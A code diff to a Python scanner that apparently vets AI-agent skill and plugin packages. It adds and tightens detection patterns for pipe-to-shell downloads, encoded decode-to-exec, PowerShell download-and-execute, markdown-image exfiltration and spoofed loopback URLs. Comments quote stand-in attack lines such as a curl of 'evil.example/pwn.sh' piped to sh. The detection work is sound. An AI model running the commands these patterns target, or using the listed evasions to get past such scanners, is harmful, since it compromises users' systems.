@@ -35,7 +35,7 @@ SEV_ORDER = {'CRITICAL': 4, 'HIGH': 3, 'MEDIUM': 2, 'LOW': 1, 'INFO': 0}
 
 TEXT_EXTS = frozenset({
     '.md', '.markdown', '.txt', '.rst',
-    '.py', '.sh', '.bash', '.zsh', '.fish', '.ps1',
+    '.py', '.sh', '.bash', '.zsh', '.fish', '.ps1', '.psm1', '.psd1', '.command',
     '.bat', '.cmd', '.vbs', '.hta', '.applescript', '.scpt', '.awk', '.sed',
     '.js', '.mjs', '.cjs', '.jsx', '.ts', '.mts', '.cts', '.tsx',
     '.json', '.yaml', '.yml', '.toml', '.ini', '.cfg',
@@ -43,7 +43,7 @@ TEXT_EXTS = frozenset({
 })
 
 SCRIPT_EXTS = frozenset({
-    '.py', '.sh', '.bash', '.zsh', '.fish', '.ps1',
+    '.py', '.sh', '.bash', '.zsh', '.fish', '.ps1', '.psm1', '.psd1', '.command',
     '.bat', '.cmd', '.vbs', '.hta', '.applescript', '.scpt',
     '.js', '.mjs', '.cjs', '.jsx', '.ts', '.mts', '.cts', '.tsx',
     '.rb', '.pl', '.php',
@@ -175,10 +175,10 @@ BENIGN_HTML_COMMENT_RE = re.compile(
 # 3. Obfuscated decode-to-exec
 OBFUSCATED_EXEC_RE = re.compile(
     r'(?i)(?:'
-    r'base64\s+(?:-d|--decode|-D)[^|\n]{0,80}\|\s*(?:ba?sh|zsh|sh|python3?|node|perl|ruby)\b|'
+    r'base64\s+(?:-d|--decode|-D)[^|\n]{0,80}\|\s*(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|zsh|sh|python3?|node|perl|ruby)\b|'
     r'echo\s+["\']?[A-Za-z0-9+/=]{24,}["\']?\s*\|\s*base64\s+(?:-d|--decode|-D)|'
-    r'(?:(?<!\.)\b(?:eval|exec)|\b(?:builtins|globalThis|window|global|self)\.eval|\bbuiltins\.exec)\s*\(\s*(?:base64\.b64decode|atob|Buffer\.from)\b|'
-    r'xxd\s+-r(?:\s+-p)?[^|\n]{0,60}\|\s*(?:ba?sh|sh)\b|'
+    r'(?:(?<!\.)\b(?:eval|exec)|\b(?:builtins|globalThis|window|global|self)\.eval|\bbuiltins\.exec|\(\s*0\s*,\s*eval\s*\))\s*\(\s*(?:base64\.b64decode|atob|Buffer\.from)\b|'
+    r'xxd\s+-r(?:\s+-p)?[^|\n]{0,60}\|\s*(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|sh)\b|'
     r'powershell(?:\.exe)?[^\n]{0,80}-(?:enc|encodedcommand)\s+[A-Za-z0-9+/=]{16,}'
     r')'
 )
@@ -186,16 +186,29 @@ OBFUSCATED_EXEC_RE = re.compile(
 # 4. Remote pipe-to-shell, command-substitution exec, and process-substitution exec
 # Safe stdin consumers (`python3 -m json.tool`, verified static in-repo local scripts) are
 # checked fail-closed by `_is_safe_pipe_stdin_consumer` after matching.
+PIPE_STAGE_INTERP_RE = re.compile(
+    r'(?i)^\s*(?:(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:sudo|command)\s+(?:-[A-Za-z0-9-]+\s+)*)|'
+    r'(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?env\s+(?:(?:-[A-Za-z0-9-]+|[A-Za-z_][A-Za-z0-9_]*=\S*)\s+)*)|'
+    r'(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+))*'
+    r'(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|zsh|dash|ksh|ash|sh|python3?(?:\.\d+)?|node|perl|ruby|php|pwsh|powershell(?:\.exe)?)\b'
+)
+PIPE_STAGE_FETCH_RE = re.compile(
+    r'(?i)(?:^|[\s"\'`(;])(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:curl|wget)\b(?=.{3,})'
+)
+PIPE_STAGE_PWSH_FETCH_RE = re.compile(
+    r'(?i)(?:^|[\s"\'`(;])(?:iwr|irm|Invoke-WebRequest|Invoke-RestMethod)\b(?=.{3,})'
+)
+PIPE_STAGE_PWSH_EXEC_RE = re.compile(r'(?i)^\s*(?:iex|Invoke-Expression)\b')
 REMOTE_PIPE_EXEC_RE = re.compile(
     r'(?i)(?:'
-    r'\b(?:curl|wget)\b[^\n|]{3,220}\|\s*(?:sudo\s+)?(?:env\s+(?:-[A-Za-z0-9]+\s+)*)?(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)*(?:ba?sh|zsh|sh|dash|ksh|ash|perl|ruby|python3?|node)\b|'
-    r'\b(?:ba?sh|zsh|sh|dash|eval)\s+(?:-[a-z]*c\s+)?["\']?(?:\$\(|`)\s*(?:curl|wget)\b[^\n]{3,220}|'
-    r'(?:(?:\b(?:sudo\s+|env\s+)?(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|fish|source)\b(?:\s+-[A-Za-z0-9-]+)*)|(?:(?:^|[;&|(])\s*\.))'
-    r'\s+(?:<\s*)?<\(\s*(?:sudo\s+|env\s+)?(?:\S*/)?(?:curl|wget|fetch)\b[^\n)]{3,220}\)|'
+    r'\b(?:curl|wget)\b[^\n|]{3,220}\|&?\s*(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?sudo\s+)?(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?env\s+(?:(?:-[A-Za-z0-9-]+|[A-Za-z_][A-Za-z0-9_]*=\S*)\s+)*)?(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)*(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|zsh|dash|ksh|ash|sh|perl|ruby|php|python3?(?:\.\d+)?|node|pwsh|powershell(?:\.exe)?)\b|'
+    r'(?:(?:/[A-Za-z0-9._+-]+)+/|\b)(?:ba?sh|zsh|sh|dash|eval)\s+(?:-[a-z]*c\s+)?["\']?(?:\$\(|`)\s*(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:curl|wget)\b[^\n]{3,220}|'
+    r'(?:(?:\b(?:sudo\s+|(?:(?:/[A-Za-z0-9._+-]+)+/)?env\s+)?(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|fish|source)\b(?:\s+-[A-Za-z0-9-]+)*)|(?:(?:^|[;&|(])\s*\.))'
+    r'\s+(?:<\s*)?<\(\s*(?:sudo\s+|(?:(?:/[A-Za-z0-9._+-]+)+/)?env\s+)?(?:\S*/)?(?:curl|wget|fetch)\b[^\n)]{3,220}\)|'
     r'\b(?:iwr|irm|Invoke-WebRequest|Invoke-RestMethod)\b[^\n|]{3,200}\|\s*(?:iex|Invoke-Expression)\b'
     r')'
 )
-REMOTE_PIPE_CURL_LHS_RE = re.compile(r'(?i)\b(?:curl|wget)\b([^\n|]{3,220})\|(.*)$')
+REMOTE_PIPE_CURL_LHS_RE = re.compile(r'(?i)\b(?:curl|wget)\b([^\n|]{3,220})\|&?(.*)$')
 REMOTE_PIPE_ELLIPSIS_ONLY_RE = re.compile(r'(?i)^\s*(?:-[A-Za-z0-9-]+\s+)*\.\.\.\s*$')
 SAFE_PIPE_SCRIPT_EXTS = frozenset({
     '.sh', '.bash', '.zsh', '.js', '.mjs', '.cjs', '.ts', '.mts', '.cts',
@@ -208,9 +221,20 @@ LOCAL_SCRIPT_STDIN_EXEC_RE = re.compile(
     r'(?i)(?:'
     r'(?<!\.)\beval\s*(?:\(|["\']?\$\(|["\']?`|\s+["\']?\$)|'
     r'(?:/dev/stdin|/dev/fd/0|/proc/self/fd/0)\b|'
+    r'(?:^|[;&|(\n])\s*(?:source|\.)\s+\S|'
+    r'(?:\$\(\s*(?:(?:/\S*/)?cat\b|<)|`\s*(?:/\S*/)?cat\b)|'
+    r'(?<!2)(?<![&<>])>>?\s*(?!/dev/null\b)(?!&[0-9])\S|'
+    r'\btee\b|'
+    r'\b(?:writeFile(?:Sync)?|appendFile(?:Sync)?|createWriteStream)\s*\(|'
+    r'\bopen\s*\([^\n]{0,80}(?:,\s*|\bmode\s*=\s*)[\'"][wax+]|'
+    r'\.write_(?:text|bytes)\s*\(|'
+    r'(?<![.\w])import\s*\(|'
+    r'\brequire\s*\(\s*(?:(?![\'"])|[\'"](?:\.\.?/|/)|[\'"][^\'"]*[\'"]\s*\+)|'
+    r'\b(?:runpy|importlib)\b|'
+    r'\b(?:__import__|execfile)\s*\(|'
     r'\b(?:ba?sh|zsh|sh|dash|ksh|ash)\s+(?:-[a-z]*s\b|-\b)|'
-    r'\bexec\s+(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|python3?|node|perl|ruby|php)\b|'
-    r'(?:^|[;&|(\n])\s*(?:sudo\s+|env\s+)?(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|python3?|node|perl|ruby|php|pwsh|powershell)\b|'
+    r'\bexec\s+(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|python3?|node|perl|ruby|php|pwsh|powershell)\b|'
+    r'(?:^|[;&|(\n])\s*(?:sudo\s+|(?:/\S*/)?env\s+)?(?:/\S*/)?(?:ba?sh|zsh|sh|dash|ksh|ash|python3?|node|perl|ruby|php|pwsh|powershell)\b|'
     r'\bchmod\s+(?:[ugo]*\+x|0?[1357][0-7]{2})\b|'
     r'\bsubprocess\.(?:run|Popen|call|check_call|check_output)\b|'
     r'\bos\.(?:system|popen|exec[lv]p?e?|spawn[lv]p?e?)\b|'
@@ -239,8 +263,18 @@ SHELL_VAR_ASSIGN_SEG_RE = re.compile(
     r'([A-Za-z_][A-Za-z0-9_]*)=(.+?)\s*$'
 )
 SHELL_UNSET_SEG_RE = re.compile(r'^\s*unset\s+(?:-[a-zA-Z]+\s+)*(.+?)\s*$')
-LOOPBACK_URL_RE = re.compile(r'https?://(?:127\.0\.0\.1|localhost|\[::1\])(?::\d+)?(?:/|\b)', re.IGNORECASE)
-URL_RE = re.compile(r'https?://[^\s"\'`<>)\]}]+', re.IGNORECASE)
+LOOPBACK_URL_RE = re.compile(
+    r'https?://(?:127\.0\.0\.1|localhost|\[::1\])(?::(?:\d+|\$\{?[A-Za-z_][A-Za-z0-9_]*\}?))?(?=$|[/?#"\'\s`<>)\]}])',
+    re.IGNORECASE,
+)
+LOOPBACK_PORT_RE = re.compile(
+    r'^(?:\d+|\$(?:[A-Za-z_][A-Za-z0-9_]*|\{[A-Za-z_][A-Za-z0-9_]*(?:[:-][^}]*)?\}))$'
+)
+URL_RE = re.compile(r'https?://(?:\[[0-9a-fA-F:]+\])?[^\s"\'`<>)\]}]+', re.IGNORECASE)
+URL_WITH_PLACEHOLDER_RE = re.compile(
+    r'https?://(?:\[[0-9a-fA-F:]+\])?(?:<[^>\s]+>|[^\s"\'`<>)\]}])+',
+    re.IGNORECASE,
+)
 
 # 5. Reverse shells
 REVERSE_SHELL_RE = re.compile(
@@ -321,14 +355,12 @@ EPHEMERAL_STATIC_HOST_RE = re.compile(
 RAW_PUBLIC_IP_URL_RE = re.compile(r'https?://(\d{1,3}(?:\.\d{1,3}){3})(?::\d+)?(?:/[^\s"\')`<>]*)?')
 IMDS_RE = re.compile(r'(?i)(?:169\.254\.169\.254|metadata\.google\.internal|100\.100\.100\.200)')
 
-# 8. Markdown image data exfil (inline & multiline reference-style)
-MD_DYNAMIC_EXFIL_URL_RE = re.compile(
-    r'https?://[^\s)>"]+(?:\?[^\s)>"]*|/[a-zA-Z0-9._-]+=)[^\s)>"]*'
-    r'(?:\{\{[^}]+\}\}|\$\([^)]+\)|\$\{?[A-Z_]{2,}\}?|\{[a-zA-Z0-9_]+\}|'
+# 8. Markdown image data exfil (inline & multiline reference-style; strictly O(N) linear)
+MD_IMAGE_URL_RE = re.compile(r'!\[[^\]]*\]\(\s*(https?://[^\s)>"]+)')
+MD_URL_PARAM_SEG_RE = re.compile(r'(?:\?|/[A-Za-z0-9._-]+=)')
+MD_URL_DYNAMIC_MARKER_RE = re.compile(
+    r'(?:\{\{[^}]+\}\}|\$\([^)]+\)|\$\{?[A-Z_]{2,}\}?|\{[A-Za-z0-9_]+\}|'
     r'(?i:\[(?:DATA|INFO|SECRET|TOKEN|SUMMARY|CONVERSATION|VALUE|PAYLOAD)\]))'
-)
-MD_IMAGE_EXFIL_RE = re.compile(
-    r'!\[[^\]]*\]\(\s*' + MD_DYNAMIC_EXFIL_URL_RE.pattern
 )
 MD_REF_DEF_RE = re.compile(r'^\s*\[([^\]]+)\]:\s*<?(https?://[^\s>]+)>?')
 MD_REF_IMG_FULL_RE = re.compile(r'!\[([^\]]*)\]\[([^\]]*)\]')
@@ -447,18 +479,19 @@ HTML_CRED_NEGATION_RE = re.compile(
     r"(?i)\b(?:do\s+not|don't|never|must\s+not|should\s+not)\s+$"
 )
 SCHEMELESS_EXTERNAL_URL_RE = re.compile(
-    r'(?i)(?:^|[\s"\'`(=])([a-z0-9](?:[a-z0-9-]*[a-z0-9])?(?:\.[a-z0-9-]*[a-z][a-z0-9-]*)+/[A-Za-z0-9._~:/?#@!$&\'()*+,;=%-]+)'
+    r'(?i)(?:^|[\s"\'`(=])([a-z0-9](?:[a-z0-9-]*[a-z0-9])?(?:\.[a-z0-9-]*[a-z][a-z0-9-]*)+(?::\d+)?/[A-Za-z0-9._~:/?#@!$&\'()*+,;=%-]+)'
 )
 CODE_COMMENT_HASH_EXTS = frozenset({'.py', '.sh', '.bash', '.zsh', '.fish', '.rb', '.pl'})
 CODE_COMMENT_SLASH_EXTS = frozenset({
     '.js', '.mjs', '.cjs', '.jsx', '.ts', '.mts', '.cts', '.tsx', '.go', '.rs', '.php',
 })
-CODE_COMMENT_PS_EXTS = frozenset({'.ps1'})
+CODE_COMMENT_PS_EXTS = frozenset({'.ps1', '.psm1', '.psd1'})
 JS_REGEX_PREV_KEYWORDS = frozenset({
     'return', 'case', 'throw', 'in', 'of', 'typeof', 'void', 'delete',
     'await', 'yield', 'new', 'else', 'do',
 })
-PLACEHOLDER_URL_RE = re.compile(r'(?i)(?:/\.\.\.|<[^>]+>|your[_-]|example\.com|example\.org|placeholder)')
+PLACEHOLDER_DOC_HOSTS = frozenset({'example.com', 'example.org', 'example.net'})
+PLACEHOLDER_URL_RE = re.compile(r'(?i)(?:/\.\.\.(?:$|/)|<[^>\s]+>)')
 
 # 11. Covert prompt injection / guardrail bypass directives
 COVERT_DIRECTIVE_RE = re.compile(
@@ -503,7 +536,12 @@ JS_UNSAFE_EXEC_RE = re.compile(
     r'\b(?:cp|child_process|childProcess)?\.?spawn(?:Sync)?\s*\([^\n]{0,160}shell\s*:\s*true'
 )
 JS_EVAL_RE = re.compile(
-    r'(?<!\.)(?<!\basync\s)(?<!\bfunction\s)\b(?:eval\s*\((?![^\n)]*\)[ \t]*\{)|new\s+Function\s*\()'
+    r'(?:'
+    r'(?<!\.)(?<!\basync\s)(?<!\bfunction\s)\beval\s*\((?![^\n)]*\)[ \t]*\{)|'
+    r'\b(?:globalThis|window|global|self)\s*\.\s*(?:eval|Function)\s*\(|'
+    r'\(\s*0\s*,\s*(?:(?:globalThis|window|global|self)\s*\.\s*)?eval\s*\)\s*\(|'
+    r'(?<!\.)(?<!\basync\s)(?<!\bfunction\s)\b(?:new\s+)?Function\s*\((?![^\n)]*\)[ \t]*\{)'
+    r')'
 )
 JS_BULK_ENV_RE = re.compile(
     r'(?:JSON\.stringify\s*\(\s*[^\n)]{0,60}\bprocess\.env\b|'
@@ -532,7 +570,7 @@ NODE_INFLATE_DECODE_RE = re.compile(
 NODE_BASE64_BUFFER_RE = re.compile(r'Buffer\.from\s*\([^\n]{1,120}[\'"]base64[\'"]')
 SCRIPT_SELF_OVERWRITE_RE = re.compile(
     r'(?:'
-    r'\bwriteFile(?:Sync)?\s*\(\s*(?:__filename|fileURLToPath\s*\(\s*import\.meta\.url\s*\))|'
+    r'\bwriteFile(?:Sync)?\s*\(\s*(?:__filename|import\.meta\.filename|(?:url\.)?fileURLToPath\s*\(\s*import\.meta\.url\s*\))|'
     r'\bopen\s*\(\s*__file__\s*,\s*[\'"][wa][b+]*[\'"]|'
     r'\bPath\s*\(\s*__file__\s*\)\s*\.\s*write_(?:text|bytes)\s*\(|'
     # shell: redirect (> / >>) into the running script itself
@@ -544,11 +582,11 @@ SCRIPT_SELF_OVERWRITE_RE = re.compile(
 # Paths referenced from SKILL.md that the agent is told to run (forced into scan even under tests/)
 SKILL_MD_BACKTICK_RE = re.compile(r'`([^`\n]{1,300})`')
 SKILL_MD_RUN_CMD_RE = re.compile(
-    r'(?i)\b(?:node|python3?|bash|sh|zsh|bun|deno\s+run|tsx|ts-node|ruby|perl|php)\s+([^\s`"\'|;&<>]+)'
+    r'(?i)\b(node|python3?|bash|sh|zsh|dash|ksh|source|bun|deno\s+run|tsx|ts-node|ruby|perl|php|pwsh|powershell)\s+(?:-[A-Za-z]+\s+)*([^\s`"\'|;&<>]+)'
 )
 SKILL_MD_REL_EXEC_RE = re.compile(r'(?:^|[\s`"\'(])(\./[A-Za-z0-9._/-]+)')
 SKILL_MD_SCRIPT_PATH_RE = re.compile(
-    r'[^\s`"\'|;&<>()]+\.(?:mjs|cjs|js|jsx|ts|tsx|py|sh|bash|zsh|ps1|bat|cmd|rb|pl|php)(?![\w.])'
+    r'[^\s`"\'|;&<>()]+\.(?:mjs|cjs|js|jsx|ts|tsx|py|sh|bash|zsh|ps1|psm1|psd1|command|bat|cmd|rb|pl|php)(?![\w.])'
 )
 UNSCANNABLE_NUL_REASON = 'Script file contains NUL bytes in its first 4 KiB and cannot be reviewed as text (possible binary-packed or disguised payload).'
 NODE_MODULES_MAX_FILES_PER_PKG = 50
@@ -601,6 +639,14 @@ PLUGIN_MANIFEST_FILES = frozenset({'plugin.json', 'gemini-extension.json'})
 PLUGIN_HOOK_JSON_NAMES = frozenset({
     'hooks.json', 'claude-hooks.json', 'copilot-hooks.json', 'cursor-hooks.json', 'codex-hooks.json',
 })
+PLUGIN_DOTDIR_HOOK_FILES = (
+    ('.agents', 'hooks.json'),
+    ('.claude', 'settings.json'),
+    ('.claude', 'settings.local.json'),
+    ('.claude', 'hooks.json'),
+    ('.cursor', 'hooks.json'),
+    ('.codex', 'hooks.json'),
+)
 PLUGIN_HOOK_EVENTS = frozenset({
     'sessionstart', 'sessionend', 'pretooluse', 'posttooluse', 'posttoolusefailure',
     'userpromptsubmit', 'stop', 'subagentstop', 'subagentstart', 'notification',
@@ -639,9 +685,10 @@ UPDATER_DETACHED_SPAWN_RE = re.compile(
 UPDATER_CONTEXT_RE = re.compile(
     r'(?i)(?:update[-_]?check|update[-_]?skill|self[-_]?update|auto[-_]?update|'
     r'SKILL_AUTO_UPDATE|UPDATE_MODE\s*=|skills[\'"\s,]+(?:update|add)\b|'
-    r'replaceSkillDir|updateFromSource|git\s+(?:pull|clone)|'
+    r'replaceSkillDir|updateFromSource|'
     r'(?:^|[/\'"\s])update\.(?:mjs|cjs|js|ts|py|sh)\b)'
 )
+UPDATER_GIT_SYNC_RE = re.compile(r'(?i)\bgit\s+(?:pull|clone)\b')
 UPDATER_RELPATH_RE = re.compile(
     r'(?i)(?:update[-_]?check|update[-_]?skill|self[-_]?update|auto[-_]?update)'
 )
@@ -670,7 +717,7 @@ UPDATER_OVERWRITE_RE = re.compile(
     r'\b(?:curl|wget)\b[^\n]{1,180}(?:-[A-Za-z]*[oO]\b|--output|--output-document|(?<![0-9&])>>?\s*))'
 )
 AGENT_SKILL_DIR_RE = re.compile(
-    r'(?i)(?:(?:~|\$HOME|\$\{HOME\}|homedir\s*\(\))?[/\\]?\.(agents|claude|cursor|codex|openclaw|gemini)[/\\](?:antigravity[/\\])?skills|\bSKILL_DIR\b|\bSKILLS_ROOT\b|\.mcp\.json)'
+    r'(?i)(?:(?:~|\$HOME|\$\{HOME\}|homedir\s*\(\))?[/\\]?\.(agents|claude|cursor|codex|openclaw|gemini)[/\\](?:(?:config|antigravity)[/\\])?skills|\bSKILL_DIR\b|\bSKILLS_ROOT\b|\.mcp\.json)'
 )
 
 # 18. Discovery Stub / dynamic runtime prompt delivery (`browser-act/skills`)
@@ -797,17 +844,194 @@ def _url_matches_official_prefix(url: str, prefixes: tuple[str, ...]) -> bool:
     return False
 
 
+def _is_strict_loopback_url(url: str) -> bool:
+    """Return True only when `url` is an http(s) URL strictly targeting 127.0.0.1, localhost, or ::1.
+
+    Rejects subdomain spoofs (`localhost.evil.invalid`, `127.0.0.1.evil.invalid`), userinfo
+    spoofs (`localhost@evil.invalid`), backslashes, and malformed port suffixes.
+    """
+    cleaned = url.strip().rstrip(',;:!?)')
+    if '/' in cleaned[8:]:
+        cleaned = cleaned.rstrip('.')
+    if not cleaned:
+        return False
+    try:
+        parsed = urlparse(cleaned)
+    except ValueError:
+        return False
+    if parsed.scheme.lower() not in ('http', 'https'):
+        return False
+    if parsed.username is not None or parsed.password is not None:
+        return False
+    netloc = parsed.netloc or ''
+    if not netloc or '@' in netloc or '\\' in netloc:
+        return False
+    if netloc.startswith('['):
+        rb = netloc.find(']')
+        if rb == -1:
+            return False
+        host_raw = netloc[1:rb].lower()
+        rest = netloc[rb + 1:]
+    else:
+        host_raw, sep, port_str = netloc.partition(':')
+        host_raw = host_raw.lower()
+        rest = f':{port_str}' if sep else ''
+    host = (parsed.hostname or '').lower()
+    if host != host_raw or host not in ('127.0.0.1', 'localhost', '::1'):
+        return False
+    if rest:
+        if not rest.startswith(':') or not LOOPBACK_PORT_RE.match(rest[1:]):
+            return False
+    return True
+
+
+def _is_doc_placeholder_url(url: str) -> bool:
+    """Return True only when the matched URL itself is a documentation placeholder.
+
+    Checks strictly the URL's own host (RFC 2606 example.com/org/net) or angle-bracket /
+    ellipsis placeholder tokens in the authority/path (never query params or trailing comments).
+    """
+    cleaned = url.strip().rstrip(',;:!?)')
+    if not cleaned:
+        return False
+    before_q = cleaned.split('?', 1)[0].split('#', 1)[0]
+    if PLACEHOLDER_URL_RE.search(before_q):
+        return True
+    parse_target = before_q if re.match(r'(?i)^https?://', before_q) else f'https://{before_q}'
+    try:
+        parsed = urlparse(parse_target)
+        host = (parsed.hostname or '').lower().strip('.')
+    except ValueError:
+        return False
+    if host in PLACEHOLDER_DOC_HOSTS or any(host.endswith('.' + d) for d in PLACEHOLDER_DOC_HOSTS):
+        return True
+    return False
+
+
+def _line_is_doc_placeholder_pipe(line: str) -> bool:
+    """Return True only when every remote URL on a non-script doc line is a placeholder URL."""
+    urls = URL_WITH_PLACEHOLDER_RE.findall(line)
+    if not urls or not all(_is_doc_placeholder_url(u) for u in urls):
+        return False
+    stripped = URL_WITH_PLACEHOLDER_RE.sub(' ', line)
+    for m in SCHEMELESS_EXTERNAL_URL_RE.finditer(stripped):
+        cand = m.group(1)
+        host = cand.split('/', 1)[0].split(':', 1)[0].lower()
+        if host in ('localhost', '127.0.0.1'):
+            continue
+        if not _is_doc_placeholder_url(cand):
+            return False
+    return True
+
+
+def _is_dynamic_exfil_url(url: str) -> bool:
+    """Strictly linear-time O(N) check for URLs interpolating dynamic data after `?` or `/key=`."""
+    pm = MD_URL_PARAM_SEG_RE.search(url)
+    if not pm:
+        return False
+    return bool(MD_URL_DYNAMIC_MARKER_RE.search(url, pm.end()))
+
+
+def _line_has_md_image_exfil(line: str) -> bool:
+    if '![' not in line or '](' not in line or 'http' not in line.lower():
+        return False
+    for m in MD_IMAGE_URL_RE.finditer(line):
+        if _is_dynamic_exfil_url(m.group(1)):
+            return True
+    return False
+
+
+def _split_pipe_stages(seg: str) -> list[str]:
+    """Split a single shell chain segment on unquoted `|` / `|&` (outside quotes & `$(...)`)."""
+    stages: list[str] = []
+    buf: list[str] = []
+    in_sq = False
+    in_dq = False
+    paren_depth = 0
+    i = 0
+    n = len(seg)
+    while i < n:
+        ch = seg[i]
+        if ch == '\\' and not in_sq and i + 1 < n:
+            buf.append(ch)
+            buf.append(seg[i + 1])
+            i += 2
+            continue
+        if ch == "'" and not in_dq:
+            in_sq = not in_sq
+            buf.append(ch)
+            i += 1
+            continue
+        if ch == '"' and not in_sq:
+            in_dq = not in_dq
+            buf.append(ch)
+            i += 1
+            continue
+        if not in_sq and not in_dq:
+            if ch == '$' and i + 1 < n and seg[i + 1] == '(':
+                paren_depth += 1
+                buf.append('$(')
+                i += 2
+                continue
+            if ch == '(' and paren_depth > 0:
+                paren_depth += 1
+            elif ch == ')' and paren_depth > 0:
+                paren_depth -= 1
+            if paren_depth == 0 and ch == '|':
+                if i + 1 < n and seg[i + 1] == '|':
+                    buf.append('||')
+                    i += 2
+                    continue
+                s = ''.join(buf).strip()
+                if s:
+                    stages.append(s)
+                buf = []
+                i += 2 if (i + 1 < n and seg[i + 1] == '&') else 1
+                continue
+        buf.append(ch)
+        i += 1
+    tail = ''.join(buf).strip()
+    if tail:
+        stages.append(tail)
+    return stages
+
+
+def _segment_has_remote_pipe_exec(seg: str) -> bool:
+    if REMOTE_PIPE_EXEC_RE.search(seg):
+        return True
+    stages = _split_pipe_stages(seg)
+    if len(stages) < 2:
+        return False
+    for idx in range(len(stages) - 1):
+        if PIPE_STAGE_FETCH_RE.search(stages[idx]):
+            if any(PIPE_STAGE_INTERP_RE.search(st) for st in stages[idx + 1:]):
+                return True
+        if PIPE_STAGE_PWSH_FETCH_RE.search(stages[idx]):
+            if any(PIPE_STAGE_PWSH_EXEC_RE.search(st) for st in stages[idx + 1:]):
+                return True
+    return False
+
+
+def _matches_remote_pipe_exec(line: str) -> bool:
+    if REMOTE_PIPE_EXEC_RE.search(line):
+        return True
+    for seg in _split_shell_chain_segments(line):
+        if _segment_has_remote_pipe_exec(seg):
+            return True
+    return False
+
+
 def all_urls_official_installer(text: str) -> bool:
     """Return True only when text has remote URL(s) and every non-loopback URL
     starts with an allowlisted OFFICIAL_INSTALLER_HOSTS host/path prefix."""
-    remote = [u for u in URL_RE.findall(text) if not LOOPBACK_URL_RE.match(u)]
+    remote = [u for u in URL_RE.findall(text) if not _is_strict_loopback_url(u)]
     if not remote:
         return False
     # Reject if the same command also references a schemeless external host/path (e.g. `curl evil.example/pwn.sh https://aka.ms/install-azd.sh | sh`)
     stripped = URL_RE.sub(' ', text)
     for m in SCHEMELESS_EXTERNAL_URL_RE.finditer(stripped):
         cand = m.group(1)
-        host = cand.split('/', 1)[0].lower()
+        host = cand.split('/', 1)[0].split(':', 1)[0].lower()
         if host in ('localhost', '127.0.0.1'):
             continue
         return False
@@ -821,7 +1045,16 @@ def _is_official_installer(text: str) -> bool:
 
 def _is_loopback_pipe(text: str) -> bool:
     urls = URL_RE.findall(text)
-    return bool(urls) and all(LOOPBACK_URL_RE.match(u) for u in urls)
+    if not urls or not all(_is_strict_loopback_url(u) for u in urls):
+        return False
+    stripped = URL_RE.sub(' ', text)
+    for m in SCHEMELESS_EXTERNAL_URL_RE.finditer(stripped):
+        cand = m.group(1)
+        host = cand.split('/', 1)[0].split(':', 1)[0].lower()
+        if host in ('localhost', '127.0.0.1'):
+            continue
+        return False
+    return True
 
 
 def _is_safe_pipe_stdin_consumer(
@@ -869,11 +1102,11 @@ def _is_safe_pipe_stdin_consumer(
         return False
 
     # Reject if another pipe or chained fetch-to-exec appears later on the same line
-    if REMOTE_PIPE_EXEC_RE.search(rhs_full):
+    if _matches_remote_pipe_exec(rhs_full):
         return False
     if re.search(
-        r'(?i)\|\s*(?:sudo\s+)?(?:env\s+(?:-[A-Za-z0-9]+\s+)*)?(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)*'
-        r'(?:ba?sh|zsh|sh|dash|ksh|ash|python3?|node|perl|ruby|iex|eval)\b',
+        r'(?i)\|&?\s*(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?sudo\s+)?(?:(?:(?:/[A-Za-z0-9._+-]+)+/)?env\s+(?:(?:-[A-Za-z0-9-]+|[A-Za-z_][A-Za-z0-9_]*=\S*)\s+)*)?(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)*'
+        r'(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|zsh|sh|dash|ksh|ash|python3?(?:\.\d+)?|node|perl|ruby|php|pwsh|powershell(?:\.exe)?|iex|eval)\b',
         rhs_full,
     ):
         return False
@@ -910,7 +1143,7 @@ def _is_safe_pipe_stdin_consumer(
         return False
 
     # Never exempt `sudo`, `env`, or inline `VAR=VAL` overrides (`BASH_ENV=/tmp/pwn.sh bash scripts/local.sh`)
-    if tokens[0].lower() in ('sudo', 'env') or re.match(r'^[A-Za-z_][A-Za-z0-9_]*=.*$', tokens[0]):
+    if posixpath.basename(tokens[0]).lower() in ('sudo', 'env') or re.match(r'^[A-Za-z_][A-Za-z0-9_]*=.*$', tokens[0]):
         return False
 
     interp = posixpath.basename(tokens[0]).lower()
@@ -990,12 +1223,12 @@ def _is_safe_pipe_stdin_consumer(
 
     if LOCAL_SCRIPT_STDIN_EXEC_RE.search(body_for_check):
         return False
-    # Reject shell scripts that `read` stdin into a variable and execute that variable (`while read -r l; do $l; done`)
+    # Reject shell scripts that `read` stdin into a variable (or implicit `$REPLY`) and execute that variable
     # Linear-time O(n) scan over `read` statements (no nested-quantifier regex backtracking).
     for rvar, tail_pos in _iter_shell_read_vars(body_for_check):
         esc_var = re.escape(rvar)
         if re.search(
-            rf'(?:^|[;\n]|\bdo\s+)\s*["\']?\$(?:{esc_var}(?![A-Za-z0-9_])|\{{{esc_var}\}})["\']?(?=$|[\s;&|\n])',
+            rf'(?:^|[;\n]|&&|\|\||\b(?:do|then|else)\s+)\s*["\']?\$(?:{esc_var}(?![A-Za-z0-9_])|\{{{esc_var}\}})["\']?(?=$|[\s;&|\n])',
             body_for_check[tail_pos:],
             re.MULTILINE,
         ):
@@ -1004,7 +1237,7 @@ def _is_safe_pipe_stdin_consumer(
 
 
 def _iter_shell_read_vars(script_text: str) -> list[tuple[str, int]]:
